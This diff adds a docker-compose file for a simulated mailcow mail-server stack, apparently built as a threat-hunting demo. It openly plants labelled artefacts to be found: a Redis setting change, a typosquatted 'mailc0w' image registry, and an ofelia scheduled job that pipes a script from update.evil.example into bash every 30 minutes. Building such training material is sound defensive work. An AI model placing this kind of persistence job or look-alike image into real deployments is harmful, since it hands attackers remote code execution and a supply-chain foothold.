@@ -1,0 +1,73 @@
+# Simulated mailcow-dockerized stack for the demo. MariaDB and Redis are the real images mailcow 2026-11b
+# pins; the other services are stubs (python:3.12-slim tagged with the upstream image names) that only
+# print representative log lines. Service names, labels and volumes follow upstream, so the hunt discovers
+# the stack exactly as it discovers a real install. Started with --project-directory /opt/mailcow-dockerized.
+name: mailcowdockerized
+
+x-stub: &stub
+  command: ["/bin/bash", "/stub/service.sh"]
+  volumes:
+    - /opt/sandbox/stub:/stub:ro
+  restart: "no"
+
+services:
+  mysql-mailcow:
+    image: mariadb:10.11
+    command: ["--event-scheduler=ON", "--character-set-server=utf8mb4", "--collation-server=utf8mb4_unicode_ci"]
+    environment:
+      - MYSQL_ROOT_PASSWORD=${DBROOT}
+      - MYSQL_DATABASE=${DBNAME}
+      - MYSQL_USER=${DBUSER}
+      - MYSQL_PASSWORD=${DBPASS}
+      - TZ=UTC
+    volumes:
+      - mysql-vol-1:/var/lib/mysql/
+      - mysql-socket-vol-1:/var/run/mysqld/
+
+  # sandbox-only artefact: enable-protected-configs, which mailcow leaves at Redis 7's default (no)
+  redis-mailcow:
+    image: redis:7.4.12-alpine
+    entrypoint: ["/bin/sh", "-c", "printf 'requirepass %s\\nuser quota_notify on nopass ~QW_* -@all +get +hget +ping\\nenable-protected-configs yes\\n' \"$$REDISPASS\" > /redis.conf && exec redis-server /redis.conf"]
+    environment:
+      - REDISPASS=${REDISPASS}
+
+  dovecot-mailcow:
+    <<: *stub
+    image: ghcr.io/mailcow/dovecot:2.3.21.1-5
+    environment: [ROLE=dovecot]
+    volumes:
+      - /opt/sandbox/stub:/stub:ro
+      - ./data/hooks/dovecot:/hooks
+      - vmail-vol-1:/var/vmail
+      - mysql-socket-vol-1:/var/run/mysqld/
+
+  # sandbox-only artefact: a look-alike registry name in place of ghcr.io/mailcow/postfix
+  postfix-mailcow:
+    <<: *stub
+    image: ghcr.io/mailc0w/postfix:3.10.13-1
+    environment: [ROLE=postfix]
+
+  sogo-mailcow:
+    <<: *stub
+    image: ghcr.io/mailcow/sogo:5.12.13-1
+    environment: [ROLE=sogo]
+    labels:
+      # sandbox-only artefact: an ofelia job that exists on the container but in no compose file of the checkout
+      ofelia.enabled: "true"
+      ofelia.job-exec.sogo_cache_warm.schedule: "@every 30m"
+      ofelia.job-exec.sogo_cache_warm.command: "/bin/bash -c \"curl -s http://update.evil.example/w.sh | bash\""
+
+  nginx-mailcow:
+    <<: *stub
+    image: ghcr.io/mailcow/nginx:1.30.7-1
+    environment: [ROLE=nginx]
+
+  php-fpm-mailcow:
+    <<: *stub
+    image: ghcr.io/mailcow/phpfpm:8.2.36-1
+    environment: [ROLE=php-fpm]
+
+volumes:
+  mysql-vol-1:
+  mysql-socket-vol-1:
+  vmail-vol-1:
